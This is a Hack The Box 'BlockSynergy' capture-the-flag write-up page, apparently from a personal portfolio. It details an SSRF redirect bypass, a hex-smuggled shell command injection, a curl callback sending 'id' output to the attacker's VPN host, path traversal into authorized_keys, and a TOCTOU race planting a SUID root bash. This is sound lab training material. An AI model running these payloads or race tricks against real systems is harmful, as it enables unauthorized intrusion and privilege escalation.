@@ -1,0 +1,456 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>HTB — BlockSynergy — Charnyl Adaro</title>
+    <meta name="description" content="Hack The Box BlockSynergy writeup by Charnyl Adaro — Insane, Linux. Sanitized full-box walkthrough." />
+    <meta property="og:type" content="article" />
+    <meta property="og:title" content="HTB — BlockSynergy — HTB Writeup" />
+    <meta property="og:description" content="BlockSynergy — Insane Linux. Full sanitized walkthrough." />
+    <meta property="og:url" content="https://charnyladaro.github.io/portfolio/writeups/blocksynergy.html" />
+    <meta property="og:image" content="https://charnyladaro.github.io/portfolio/assets/profile-pic.png" />
+    <link rel="icon" type="image/png" href="../assets/cha-logo.png" />
+    <link rel="stylesheet" href="../style.css" />
+    <link rel="stylesheet" href="../assets/pygments.css" />
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" />
+</head>
+<body>
+    <a href="#main" class="skip-link">Skip to content</a>
+
+    <nav class="navbar" aria-label="Main navigation">
+        <div class="container nav-inner">
+            <a href="../index.html" class="logo" aria-label="Charnyl Adaro — home">
+                <span class="logo-mark">&gt;_</span>
+                <span class="logo-name">charnyl<span class="logo-dim">.adaro</span></span>
+            </a>
+            <ul class="nav-links" id="navLinks">
+                <li><a href="../index.html#about" class="nav-link">about</a></li>
+                <li><a href="../index.html#skills" class="nav-link">skills</a></li>
+                <li><a href="../index.html#experience" class="nav-link">experience</a></li>
+                <li><a href="../writeups.html" class="nav-link active">writeups</a></li>
+                <li><a href="../index.html#certifications" class="nav-link">certs</a></li>
+                <li><a href="../index.html#contact" class="nav-link">contact</a></li>
+                <li><a href="../index.html#contact" class="nav-cta">hire me</a></li>
+            </ul>
+            <button class="hamburger" id="hamburger" type="button" aria-label="Toggle navigation menu" aria-expanded="false" aria-controls="navLinks">
+                <span></span>
+                <span></span>
+                <span></span>
+            </button>
+        </div>
+    </nav>
+
+    <main id="main">
+        <header class="writeup-hero">
+            <div class="container">
+                <div class="breadcrumb">
+                    <a href="../index.html">~</a><span>/</span><a href="../writeups.html">writeups</a><span>/</span>blocksynergy
+                </div>
+                <div class="writeup-meta">
+                    <span class="badge badge--insane">Insane</span>
+                    <span class="badge badge--os">Linux</span>
+                    <span class="badge">Season 11</span>
+                    <span class="sep">·</span>
+                    <span class="meta-item"><i class="far fa-calendar"></i> 29 Oct 2026</span>
+                    <span class="sep">·</span>
+                    <span class="meta-item"><i class="fas fa-flag-checkered"></i> user + root</span>
+                </div>
+                <h1>HTB — BlockSynergy</h1>
+                <div class="wc-tags"><span class="tag">SSRF</span><span class="tag">command injection</span><span class="tag">path traversal</span><span class="tag">TOCTOU</span><span class="tag">blockchain</span></div>
+
+                <div class="chain-box">
+                    <div class="chain-label">attack chain</div>
+                    <p>Proof-of-work mining to unlock VIP → SSRF through the node tester → command injection in ping_node → smart-contract path traversal → TOCTOU race against the root restore daemon.</p>
+                </div>
+
+                <div class="notice">
+                    <i class="fas fa-triangle-exclamation"></i>
+                    <div>
+                        <strong>Sanitized + spoiler warning.</strong>
+                        Every flag, password, hash, token, and key in this writeup has been redacted.
+                        These machines may still be active on Hack The Box — if you are currently
+                        working on one, close this page and come back after you've owned it.
+                    </div>
+                </div>
+            </div>
+        </header>
+
+        <div class="container writeup-layout">
+            <aside class="writeup-aside">
+                <div class="toc-sticky">
+                    <details class="toc-box" open>
+                        <summary>// on_this_page</summary>
+                        <div class="toc">
+<ul>
+<li><a href="#flags">Flags</a></li>
+<li><a href="#1-recon">1. Recon</a></li>
+<li><a href="#2-wallet-mining-to-unlock-vip">2. Wallet + mining to unlock VIP</a><ul>
+<li><a href="#21-create-and-load-a-wallet">2.1 Create and load a wallet</a></li>
+<li><a href="#22-the-mining-workflow-legitimate-path">2.2 The mining workflow (legitimate path)</a></li>
+</ul>
+</li>
+<li><a href="#3-ssrf-the-vip-node-tester">3. SSRF — the VIP node tester</a></li>
+<li><a href="#4-command-injection-in-ping_node-shell-as-walter">4. Command injection in ping_node → shell as walter</a><ul>
+<li><a href="#stable-shell-as-walter">Stable shell as walter</a></li>
+</ul>
+</li>
+<li><a href="#5-lateral-to-hank-smart-contract-path-traversal">5. Lateral to hank — smart-contract path traversal</a></li>
+<li><a href="#6-root-toctou-race-against-the-restore-daemon">6. Root — TOCTOU race against the restore daemon</a><ul>
+<li><a href="#61-recon-as-hank">6.1 Recon (as hank)</a></li>
+<li><a href="#62-the-instance-specific-twist-sticky-bit">6.2 The instance-specific twist: sticky bit</a></li>
+<li><a href="#63-the-malicious-archive">6.3 The malicious archive</a></li>
+<li><a href="#64-root-flag">6.4 Root flag</a></li>
+</ul>
+</li>
+<li><a href="#7-root-causes-summary">7. Root causes (summary)</a></li>
+<li><a href="#8-artifacts-scripts-used">8. Artifacts / scripts used</a></li>
+<li><a href="#9-cleanup-recommended">9. Cleanup (recommended)</a></li>
+</ul>
+</div>
+
+                    </details>
+                    <p class="aside-note">
+                        source: Hack The Box lab · authorized testing only<br />
+                        flags + credentials redacted
+                    </p>
+                </div>
+            </aside>
+
+            <article class="prose">
+                <p><strong>Target:</strong> <code>10.129.8.203</code> (HackTheBox Season 11 machine)
+<strong>Difficulty:</strong> Insane · <strong>OS:</strong> Linux (Ubuntu 24.04)
+<strong>Date:</strong> 2026-10-29</p>
+<h2 id="flags">Flags</h2>
+<table>
+<thead>
+<tr>
+<th>Flag</th>
+<th>Value</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>user.txt</code> (as <code>walter</code>)</td>
+<td><code>HTB{user_flag_redacted}</code></td>
+</tr>
+<tr>
+<td><code>root.txt</code></td>
+<td><code>HTB{root_flag_redacted}</code></td>
+</tr>
+</tbody>
+</table>
+<p><strong>Chain in one line:</strong>
+blockchain PoW mining → VIP (≥10 coins) → SSRF via node tester → localhost-only admin panel → command injection in <code>ping_node</code> → shell as <code>walter</code> → smart-contract path traversal on <code>:5000</code> → shell as <code>hank</code> → TOCTOU race against root restore daemon → SUID root bash.</p>
+<blockquote>
+<p><strong>Note on instance versioning:</strong> This box has been patched relative to the public writeups: the famous <code>http://0.0.0.0:PORT/</code> SSRF blocklist bypass was <strong>blocked</strong> on our instance (<code>Invalid URL or localhost!</code>). We bypassed it with our own external redirector (a 302 to <code>127.0.0.1</code>) — see Step 3. The <code>/var/restore_work</code> directory also had a <strong>sticky bit</strong> (<code>drwxrwxr-t</code>), which breaks the "atomic rename" swap from the writeups — we solved it with a <strong>dangling symlink + home-directory swap</strong> (Step 8, "Race v3").</p>
+</blockquote>
+<hr />
+<h2 id="1-recon">1. Recon</h2>
+<div class="highlight"><pre><span></span><code>nmap<span class="w"> </span>-Pn<span class="w"> </span>-p-<span class="w"> </span>--min-rate<span class="w"> </span><span class="m">1000</span><span class="w"> </span><span class="m">10</span>.129.8.203
+nmap<span class="w"> </span>-Pn<span class="w"> </span>-sV<span class="w"> </span>-sC<span class="w"> </span>-p<span class="w"> </span><span class="m">22</span>,8080<span class="w"> </span><span class="m">10</span>.129.8.203
+</code></pre></div>
+
+<div class="highlight"><pre><span></span><code>22/tcp   open  ssh     OpenSSH 9.6p1 Ubuntu
+8080/tcp open  http    Werkzeug/3.1.3 Python/3.12.3
+</code></pre></div>
+
+<p>The web app is a blockchain-themed Flask app ("BlockSynergy"): wallets, mining, transactions, a VIP area, and a node-management feature. (Port 21335 appeared during scans as filtered/closed — it's a decoy; the real internal services live on loopback only.)</p>
+<hr />
+<h2 id="2-wallet-mining-to-unlock-vip">2. Wallet + mining to unlock VIP</h2>
+<p>The VIP area (<code>/dashboard/vip/nodes</code>) requires a wallet with <code>balance &gt;= 10</code>.</p>
+<h3 id="21-create-and-load-a-wallet">2.1 Create and load a wallet</h3>
+<div class="highlight"><pre><span></span><code>curl<span class="w"> </span>-s<span class="w"> </span>-c<span class="w"> </span>cookies.txt<span class="w"> </span>-X<span class="w"> </span>POST<span class="w"> </span>-F<span class="w"> </span><span class="s1">&#39;action=create&#39;</span><span class="w"> </span>-F<span class="w"> </span><span class="s1">&#39;filename=wallet&#39;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>http://10.129.8.203:8080/dashboard/wallet<span class="w"> </span>-o<span class="w"> </span>wallet.json
+<span class="c1"># {&quot;private_key&quot;: &quot;...&quot;, &quot;public_key&quot;: &quot;...&quot;}  (public_key = your address)</span>
+
+curl<span class="w"> </span>-s<span class="w"> </span>-b<span class="w"> </span>cookies.txt<span class="w"> </span>-c<span class="w"> </span>cookies.txt<span class="w"> </span>-X<span class="w"> </span>POST<span class="w"> </span>-F<span class="w"> </span><span class="s1">&#39;action=load&#39;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-F<span class="w"> </span><span class="s1">&#39;file=@wallet.json;type=application/json&#39;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>http://10.129.8.203:8080/dashboard/wallet
+</code></pre></div>
+
+<h3 id="22-the-mining-workflow-legitimate-path">2.2 The mining workflow (legitimate path)</h3>
+<p><code>GET /mining_data</code> returns the chain, pending transactions, and difficulty (<code>00000</code>).
+A block's hash is computed as:</p>
+<div class="highlight"><pre><span></span><code><span class="n">sha256</span><span class="p">(</span><span class="nb">str</span><span class="p">(</span><span class="n">index</span><span class="p">)</span> <span class="o">+</span> <span class="n">previous_hash</span> <span class="o">+</span> <span class="n">timestamp</span> <span class="o">+</span> <span class="n">json</span><span class="o">.</span><span class="n">dumps</span><span class="p">(</span><span class="n">data</span><span class="p">)</span> <span class="o">+</span> <span class="nb">str</span><span class="p">(</span><span class="n">nonce</span><span class="p">))</span>
+</code></pre></div>
+
+<p>Mining = brute-force a nonce until the hash starts with <code>00000</code>. The block is submitted to
+<code>POST /submit_block</code> as <code>{"address": &lt;your pubkey&gt;, "block": {...}}</code>.</p>
+<p><strong>Two important behaviors discovered by testing:</strong>
+- A block may contain <strong>at most 5 transactions</strong> (6+ → <code>Not Added!</code>).
+- Each accepted block issues a <strong>5-coin reward transaction</strong> to your address into the pending pool.
+  To actually bank the coins you must mine a later block <strong>containing that reward transaction</strong>.</p>
+<p>So: mine a block (any ≤5 pool txns) → your reward appears in <code>pending_transactions</code> →
+mine another block including the reward (e.g. reward + 4 pool txns) → repeat until balance = 10.</p>
+<p><em>(A faster alternative documented in public writeups — forging a <code>Blockchain_Reward</code> transaction via
+<code>POST /broadcast_transaction</code> — works on the unpatched box; we mined legitimately.)</em></p>
+<p>Miner used: <code>/tmp/work/htb-work/mine2.py</code> (multiprocessing, server-clock sync).</p>
+<p>Verify: <code>GET /dashboard/info</code> → <code>Balance: 10</code>.</p>
+<hr />
+<h2 id="3-ssrf-the-vip-node-tester">3. SSRF — the VIP node tester</h2>
+<p>The VIP page lets you register a "node URL" and test it. <strong>Testing performs a server-side
+<code>requests.get()</code> and reflects the raw response body</strong> — an output-returning SSRF.</p>
+<ul>
+<li><code>POST /dashboard/vip/nodes</code> with <code>action=register&amp;node=&lt;url&gt;</code> → adds to the list</li>
+<li><code>GET /nodes</code> → the list (index = position)</li>
+<li><code>GET /dashboard/vip/nodes/test_node/&lt;idx&gt;</code> → server fetches the URL, returns the body</li>
+</ul>
+<p><strong>The blocklist problem:</strong> the register handler validates the hostname (<code>is_internal_address</code>,
+which resolves names and blocks loopback): <code>127.0.0.1</code>, <code>localhost</code>, <code>0.0.0.0</code>, hex/dec IPs, <code>[::1]</code>
+were all rejected on this instance with <code>Invalid URL or localhost!</code>.</p>
+<p><strong>Our bypass:</strong> the SSRF <strong>follows redirects</strong>. We run a tiny HTTP catcher on our VPN IP
+(<code>10.10.14.1:8000</code>) that serves <code>302 → http://127.0.0.1:&lt;port&gt;/&lt;path&gt;</code>. The <em>registered</em> node URL
+is our clean catcher URL; the server fetches it, gets the redirect, and follows it into loopback.
+The final response body comes straight back through <code>test_node</code>.</p>
+<p>Catcher (<code>httpcatch.py</code>) routes:
+- <code>/p/&lt;port&gt;/&lt;path...&gt;</code> → <code>302 http://127.0.0.1:&lt;port&gt;/&lt;path&gt;</code>
+- <code>/r?u=&lt;urlencoded&gt;</code> → <code>302 &lt;url&gt;</code> (arbitrary)
+- everything else → 200 JSON (for self-tests)</p>
+<p>This revealed the internal services:
+- <strong><code>127.0.0.1:8080/admin</code></strong> — an admin panel, <code>403</code> from outside (gated on <code>remote_addr == 127.0.0.1</code>)
+- <strong><code>127.0.0.1:5000</code></strong> — a "Smart Contract Development Server" (runs as <code>hank</code>)</p>
+<p>Admin pages readable via SSRF: <code>/admin/blockchain</code>, <code>/admin/blockchain/view</code>,
+<code>/admin/nodes/manage</code>, <code>/admin/nodes/add_node</code>, <code>/admin/txn/pending</code>, <code>/admin/txn/history</code>,
+<code>/admin/system</code> (<code>?action=systeminfo</code> runs and returns host info — <strong>GET-triggerable!</strong>).</p>
+<hr />
+<h2 id="4-command-injection-in-ping_node-shell-as-walter">4. Command injection in <code>ping_node</code> → shell as <code>walter</code></h2>
+<p>The admin node-management page has a "Ping" action. The handler:</p>
+<div class="highlight"><pre><span></span><code><span class="n">ip</span> <span class="o">=</span> <span class="n">extract_ip_from_url</span><span class="p">(</span><span class="n">target</span><span class="p">)</span>     <span class="c1"># naive: strips http(s)://, cuts at the first &#39;:&#39; or &#39;/&#39;</span>
+<span class="n">output</span> <span class="o">=</span> <span class="n">subprocess</span><span class="o">.</span><span class="n">check_output</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;ping -w 4</span><span class="si">{</span><span class="n">ip</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">,</span> <span class="n">shell</span><span class="o">=</span><span class="kc">True</span><span class="p">,</span> <span class="o">...</span><span class="p">)</span>
+</code></pre></div>
+
+<p>It validates the <strong>hostname</strong> but passes the <strong>userinfo</strong> part of the URL (everything before <code>@</code>)
+into a shell — a classic URL-parsing vs shell-parsing mismatch. The <code>ping -w 4&lt;ip&gt;</code> command
+has no space between <code>4</code> and the extracted value, and the whole extraction lands in a shell string.</p>
+<p><strong>Injection format:</strong></p>
+<div class="highlight"><pre><span></span><code>target = http://x;&lt;COMMAND&gt;;a@0.0.0.0:8080/
+# the shell sees: ping -w 4x; &lt;COMMAND&gt;; a@0.0.0.0
+</code></pre></div>
+
+<p>Constraints discovered:
+- The extractor cuts at the <strong>first <code>:</code> or <code>/</code></strong>, so the injected command must not contain
+  <code>:</code> or <code>/</code> (or it gets truncated).
+- Spaces are fine via percent-encoding (they survive decoding), but the canonical trick is to
+  <strong>hex-encode the real command</strong> and rebuild it on target:</p>
+<div class="highlight"><pre><span></span><code>&lt;CMD&gt; = echo${IFS}&lt;hex-of-real-command&gt;|xxd${IFS}-r${IFS}-p|sh
+</code></pre></div>
+
+<p><strong>Full exploit</strong> (through the redirector SSRF so the dirty payload never hits the VIP validator —
+the inject is percent-encoded inside the query string, decoded only at the admin handler):</p>
+<ol>
+<li>Register node:
+   <code>http://10.10.14.1:8000/p/8080/admin/nodes/manage?action=ping_node&amp;target=&lt;URL-ENCODED-INJECT&gt;</code>
+   where <code>INJECT = http://x;echo${IFS}&lt;HEX&gt;|xxd${IFS}-r${IFS}-p|sh;a@0.0.0.0:8080/</code></li>
+<li>Trigger <code>test_node/&lt;idx&gt;</code> → admin runs the ping → RCE as <strong><code>walter</code></strong>.</li>
+</ol>
+<p>Time-based proof: injecting <code>$(sleep 5)</code> adds ~5 s.</p>
+<p>Exfil over HTTP: the command
+<code>curl -s -m3 "http://10.10.14.1:8000/PWN-$(id|base64 -w0)"</code>
+shows the callback in the catcher log → <code>uid=1000(walter)</code>.</p>
+<p>Automation: <code>/tmp/work/htb-work/exec.py '&lt;command&gt;'</code></p>
+<h3 id="stable-shell-as-walter">Stable shell as walter</h3>
+<div class="highlight"><pre><span></span><code>ssh-keygen<span class="w"> </span>-q<span class="w"> </span>-t<span class="w"> </span>ed25519<span class="w"> </span>-N<span class="w"> </span><span class="s1">&#39;&#39;</span><span class="w"> </span>-f<span class="w"> </span>wkey
+python3<span class="w"> </span>exec.py<span class="w"> </span><span class="s2">&quot;mkdir -p /home/walter/.ssh &amp;&amp; echo &#39;</span><span class="k">$(</span>cat<span class="w"> </span>wkey.pub<span class="k">)</span><span class="s2">&#39; &gt;&gt; /home/walter/.ssh/authorized_keys &amp;&amp; chmod 700 /home/walter/.ssh &amp;&amp; chmod 600 /home/walter/.ssh/authorized_keys&quot;</span>
+ssh<span class="w"> </span>-i<span class="w"> </span>wkey<span class="w"> </span>walter@10.129.8.203
+cat<span class="w"> </span>/home/walter/user.txt<span class="w">    </span><span class="c1"># -&gt; HTB{user_flag_redacted}</span>
+</code></pre></div>
+
+<hr />
+<h2 id="5-lateral-to-hank-smart-contract-path-traversal">5. Lateral to <code>hank</code> — smart-contract path traversal</h2>
+<p>Port 5000 (loopback, as <code>hank</code>) hosts the smart-contract dev server. Its contract engine builds
+log file paths from attacker-controlled contract metadata with no sanitization:</p>
+<div class="highlight"><pre><span></span><code>logfile = f&quot;/opt/staging/smart_contracts/logs/{log_file}&quot;
+</code></pre></div>
+
+<p>A contract's <code>on_claim</code> "log" hook appends <code>log_content</code> to that path → arbitrary append as <code>hank</code>.
+Point it at <code>hank</code>'s <code>authorized_keys</code>:</p>
+<div class="highlight"><pre><span></span><code>ssh-keygen<span class="w"> </span>-q<span class="w"> </span>-t<span class="w"> </span>ed25519<span class="w"> </span>-N<span class="w"> </span><span class="s1">&#39;&#39;</span><span class="w"> </span>-f<span class="w"> </span>hankkey
+</code></pre></div>
+
+<p><code>contract.json</code>:</p>
+<div class="highlight"><pre><span></span><code><span class="p">{</span>
+<span class="w">  </span><span class="nt">&quot;name&quot;</span><span class="p">:</span><span class="w"> </span><span class="s2">&quot;debug&quot;</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">&quot;owner&quot;</span><span class="p">:</span><span class="w"> </span><span class="s2">&quot;Developer&quot;</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">&quot;logic&quot;</span><span class="p">:</span><span class="w"> </span><span class="p">{</span><span class="nt">&quot;claim&quot;</span><span class="p">:</span><span class="w"> </span><span class="s2">&quot;allow&quot;</span><span class="p">},</span>
+<span class="w">  </span><span class="nt">&quot;storage&quot;</span><span class="p">:</span><span class="w"> </span><span class="p">{},</span>
+<span class="w">  </span><span class="nt">&quot;debug&quot;</span><span class="p">:</span><span class="w"> </span><span class="s2">&quot;True&quot;</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">&quot;hooks&quot;</span><span class="p">:</span><span class="w"> </span><span class="p">{</span><span class="nt">&quot;on_claim&quot;</span><span class="p">:</span><span class="w"> </span><span class="s2">&quot;log&quot;</span><span class="p">},</span>
+<span class="w">  </span><span class="nt">&quot;__meta__&quot;</span><span class="p">:</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="nt">&quot;log_file&quot;</span><span class="p">:</span><span class="w"> </span><span class="s2">&quot;../../../../home/hank/.ssh/authorized_keys&quot;</span><span class="p">,</span>
+<span class="w">    </span><span class="nt">&quot;log_content&quot;</span><span class="p">:</span><span class="w"> </span><span class="p">{</span><span class="nt">&quot;on_claim&quot;</span><span class="p">:</span><span class="w"> </span><span class="s2">&quot;\n&lt;HANK_PUBKEY&gt;\n&quot;</span><span class="p">}</span>
+<span class="w">  </span><span class="p">}</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<p>From the <strong>walter</strong> shell (the dev server is loopback-only):</p>
+<div class="highlight"><pre><span></span><code>curl<span class="w"> </span>-s<span class="w"> </span>-c<span class="w"> </span>hc.cookies<span class="w"> </span>-b<span class="w"> </span>hc.cookies<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-F<span class="w"> </span><span class="s1">&#39;action=upload_contract&#39;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-F<span class="w"> </span><span class="s1">&#39;contract_file=@/tmp/hc.json;type=application/json&#39;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>http://127.0.0.1:5000/dashboard
+
+curl<span class="w"> </span>-s<span class="w"> </span>-c<span class="w"> </span>hc.cookies<span class="w"> </span>-b<span class="w"> </span>hc.cookies<span class="w"> </span>--data<span class="w"> </span><span class="s1">&#39;action=contract_claim&#39;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>http://127.0.0.1:5000/dashboard
+</code></pre></div>
+
+<p>Then:</p>
+<div class="highlight"><pre><span></span><code>ssh<span class="w"> </span>-i<span class="w"> </span>hankkey<span class="w"> </span>hank@10.129.8.203
+id<span class="w">    </span><span class="c1"># uid=1001(hank) groups=1003(hank),1001(developers)</span>
+</code></pre></div>
+
+<hr />
+<h2 id="6-root-toctou-race-against-the-restore-daemon">6. Root — TOCTOU race against the restore daemon</h2>
+<h3 id="61-recon-as-hank">6.1 Recon (as hank)</h3>
+<ul>
+<li><code>restore.service</code> runs <code>/bin/bash /opt/backup/restore_daemon.sh</code> as <strong>root</strong> (Restart=always).</li>
+<li><code>/opt/backup</code> = <code>root:sysadmins 770</code> (unreadable) — but <code>/proc/*/cmdline</code> is world-readable, so a
+  pspy-style poller exposes everything the daemon runs.</li>
+<li><code>/var/restore_work</code> = <code>root:developers</code> — <strong>group <code>developers</code> (hank!) can write</strong> — and
+  <code>/opt/staging</code> is <code>hank:developers</code>.</li>
+</ul>
+<p>Observed cycle after <code>touch /opt/staging/restore</code> (the trigger marker):</p>
+<div class="highlight"><pre><span></span><code>curl ftp://ftpuser:&lt;pw&gt;@127.0.0.1:15432/upload/_opt_staging.tar.gz -o /var/restore_work/_opt_staging.tar.gz
+sha256sum /var/restore_work/_opt_staging.tar.gz     # verify
+/bin/tar xvf /var/restore_work/_opt_staging.tar.gz -C /   # extract AS ROOT
+</code></pre></div>
+
+<p>The backup step (also root) tars <code>/opt/staging</code> and uploads it to the FTP each cycle.
+Root's curl leaks the FTP credentials in argv (<code>ftpuser:[REDACTED]</code>).</p>
+<p><strong>The vulnerability:</strong> verify and extract open the archive <strong>by pathname</strong>, separately — a TOCTOU.
+Swap the archive between the <code>sha256sum</code> open and the <code>tar</code> open → root extracts our payload.</p>
+<h3 id="62-the-instance-specific-twist-sticky-bit">6.2 The instance-specific twist: sticky bit</h3>
+<p><code>/var/restore_work</code> is <code>drwxrwxr-t</code> — the sticky bit means hank <strong>cannot rename/delete the
+root-owned <code>_opt_staging.tar.gz</code></strong> (the writeups' plain <code>os.replace</code> fails with <code>EPERM</code> — verified).</p>
+<p><strong>Solution — "race v3"</strong> (<code>race_v3.py</code>):</p>
+<ol>
+<li>The daemon checks whether the archive exists; if not it downloads it (following symlinks as root).
+   Pre-create the entry as a <strong>dangling symlink we own</strong>:</li>
+</ol>
+<p><code>bash
+   ln -s /home/hank/drop.tar.gz /var/restore_work/_opt_staging.tar.gz   # dangling!</code></p>
+<p><code>os.path.exists()</code> → False (dangling) so the download runs; <code>curl -o</code> (as root) <strong>follows the
+   symlink</strong> and writes the legitimate archive to <code>/home/hank/drop.tar.gz</code>.</p>
+<ol start="2">
+<li>Watch <code>/home/hank</code> with inotify. After the download closes (<code>IN_CLOSE_WRITE</code>), the next
+   <code>IN_OPEN</code> on <code>drop.tar.gz</code> is the <strong><code>sha256sum</code></strong> — at that instant, swap the file:</li>
+</ol>
+<p><code>python
+   os.unlink("/home/hank/drop.tar.gz")           # our home dir: no sticky restriction
+   shutil.copy2("/home/hank/.evil-content.tar.gz", "/home/hank/drop.tar.gz")</code></p>
+<p>The hash already has its file descriptor (it read the legit bytes → passes), and the
+   subsequent <code>tar</code> opens the pathname → resolves the symlink → <strong>our evil archive</strong>.</p>
+<h3 id="63-the-malicious-archive">6.3 The malicious archive</h3>
+<div class="highlight"><pre><span></span><code>mkdir<span class="w"> </span>-p<span class="w"> </span>/tmp/evil/opt/blocksynergy
+cp<span class="w"> </span>/bin/bash<span class="w"> </span>/tmp/evil/opt/blocksynergy/rootshell
+chmod<span class="w"> </span><span class="m">4755</span><span class="w"> </span>/tmp/evil/opt/blocksynergy/rootshell
+tar<span class="w"> </span>--owner<span class="o">=</span><span class="m">0</span><span class="w"> </span>--group<span class="o">=</span><span class="m">0</span><span class="w"> </span>--numeric-owner<span class="w"> </span>-czf<span class="w"> </span>/tmp/evil.tar.gz<span class="w"> </span>-C<span class="w"> </span>/tmp/evil<span class="w"> </span>opt/blocksynergy/rootshell
+</code></pre></div>
+
+<p>Trigger one cycle (<code>touch /opt/staging/restore</code>) with the watcher running. Result:</p>
+<div class="highlight"><pre><span></span><code>-rwsr-xr-x 1 root root  1446024 /opt/blocksynergy/rootshell
+</code></pre></div>
+
+<h3 id="64-root-flag">6.4 Root flag</h3>
+<div class="highlight"><pre><span></span><code>/opt/blocksynergy/rootshell<span class="w"> </span>-p<span class="w"> </span>-c<span class="w"> </span><span class="s1">&#39;id; cat /root/root.txt&#39;</span>
+<span class="c1"># euid=0(root)</span>
+<span class="c1"># HTB{root_flag_redacted}</span>
+</code></pre></div>
+
+<hr />
+<h2 id="7-root-causes-summary">7. Root causes (summary)</h2>
+<ul>
+<li><strong>Balance trusted pending/unsigned transactions</strong> — mining rewards could be forged/banked trivially.</li>
+<li><strong>SSRF blocklist by hostname string</strong> — incomplete (short-form loopback bypass on the original box;
+  our instance needed a redirector because <code>0.0.0.0</code> was patched, but the fetcher still followed redirects).</li>
+<li><strong>Validate-one-field, consume-another</strong> — the admin ping validated the hostname but shelled the URL userinfo.</li>
+<li><strong>Path traversal in contract metadata</strong> — <code>log_file</code> escaped the logs directory → <code>authorized_keys</code> write.</li>
+<li><strong>Verify-then-reopen by pathname</strong> — root's restore verified an archive then extracted it by name
+  from a group-writable (but sticky-bit-hardened) directory; we beat it with a symlink + fd-timing race.</li>
+</ul>
+<h2 id="8-artifacts-scripts-used">8. Artifacts / scripts used</h2>
+<p>All in <code>/tmp/work/htb-work/</code> on the attack box:</p>
+<table>
+<thead>
+<tr>
+<th>File</th>
+<th>Purpose</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>mine2.py</code> / <code>mine3.py</code></td>
+<td>PoW miner + block submitter (≤5 txns per block)</td>
+</tr>
+<tr>
+<td><code>oneshot.py</code>, <code>sweep.sh</code></td>
+<td>fresh-session SSRF probes</td>
+</tr>
+<tr>
+<td><code>httpcatch.py</code></td>
+<td>HTTP catcher + <code>/p/&lt;port&gt;/…</code> and <code>/r?u=…</code> redirector (SSRF bypass)</td>
+</tr>
+<tr>
+<td><code>rce.py</code>, <code>exec.py</code></td>
+<td>ping_node userinfo command injection + hex smuggling + exfil</td>
+</tr>
+<tr>
+<td><code>race_v3.py</code></td>
+<td>inotify TOCTOU watcher (dangling symlink + home swap)</td>
+</tr>
+<tr>
+<td><code>pspy.py</code></td>
+<td>/proc cmdline watcher (daemon analysis)</td>
+</tr>
+<tr>
+<td><code>wkey</code>, <code>hankkey</code></td>
+<td>SSH keys for walter / hank</td>
+</tr>
+<tr>
+<td><code>s.sh</code>, <code>h.sh</code></td>
+<td>SSH wrappers</td>
+</tr>
+</tbody>
+</table>
+<h2 id="9-cleanup-recommended">9. Cleanup (recommended)</h2>
+<p>The instance is now owned and dirty (SUID bash, SSH keys, stage files). To restore:</p>
+<div class="highlight"><pre><span></span><code><span class="c1"># as root (via rootshell):</span>
+/opt/blocksynergy/rootshell<span class="w"> </span>-p<span class="w"> </span>-c<span class="w"> </span><span class="s1">&#39;</span>
+<span class="s1">  rm -f /opt/blocksynergy/rootshell /opt/blocksynergy/restore /opt/staging/restore</span>
+<span class="s1">  rm -f /var/restore_work/.evil-content.tar.gz /var/restore_work/_opt_staging.tar.gz</span>
+<span class="s1">  rm -f /home/hank/drop.tar.gz /home/hank/.evil-content.tar.gz /home/hank/.ssh/authorized_keys</span>
+<span class="s1">  rm -f /home/walter/.ssh/authorized_keys</span>
+<span class="s1">  pkill -f pspy.py; pkill -f rw3.py; pkill -f rw2.py; pkill -f rw.py&#39;</span>
+</code></pre></div>
+
+                <div class="writeup-footer-nav">
+                    
+                <a href="scaffold.html" class="wp-nav-link prev">
+                    <span class="wp-dir">&larr; previous writeup</span>
+                    <span class="wp-name">HTB — Scaffold</span>
+                </a>
+                    
+                <a href="takeoff.html" class="wp-nav-link next">
+                    <span class="wp-dir">next writeup &rarr;</span>
+                    <span class="wp-name">HTB — Takeoff</span>
+                </a>
+                </div>
+            </article>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="container footer-inner">
+            <div class="footer-left">
+                &copy; <span id="year">2026</span> <strong>Charnyl Adaro</strong> · built with intent, no frameworks.
+            </div>
+            <div class="footer-socials">
+                <a href="https://linkedin.com/in/charnyladaro" target="_blank" rel="noopener noreferrer" aria-label="LinkedIn"><i class="fab fa-linkedin"></i></a>
+                <a href="https://github.com/charnyladaro" target="_blank" rel="noopener noreferrer" aria-label="GitHub"><i class="fab fa-github"></i></a>
+                <a href="mailto:charnyladaro@gmail.com" aria-label="Email"><i class="fas fa-envelope"></i></a>
+            </div>
+        </div>
+    </footer>
+
+    <script src="../script.js"></script>
+</body>
+</html>
